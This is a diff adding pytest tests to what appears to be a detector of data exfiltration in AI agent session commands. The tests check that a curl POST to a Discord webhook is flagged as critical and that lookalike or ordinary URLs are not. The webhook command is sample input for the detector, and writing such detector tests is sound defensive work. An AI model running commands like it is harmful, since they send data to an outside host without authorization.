@@ -134,6 +134,22 @@ def test_data_bearing_same_subcommand_only_and_medium():
     assert len(hits) == 1 and hits[0].severity == "critical"
 
 
+@pytest.mark.parametrize("domain", ["discord.com", "discordapp.com"])
+def test_discord_webhook_path_is_detected(domain):
+    command = f"curl https://{domain}/api/webhooks/example --data '{{}}'"
+    hits = _exfil_findings(command, None, "s", "test")
+    assert len(hits) == 1 and hits[0].severity == "critical"
+
+
+def test_known_endpoint_name_inside_unrelated_domain_is_not_a_match():
+    hits = _exfil_findings("curl https://webhook.site.example.org/status", None, "s", "test")
+    assert hits == []
+
+
+def test_ordinary_discord_page_is_not_a_webhook():
+    assert _exfil_findings("curl https://discord.com/developers/docs", None, "s", "test") == []
+
+
 def test_installed_claims_deduped_across_text_and_command():
     s = Session(agent="t", session_id="s", source_file="f", project=None)
     s.events = [
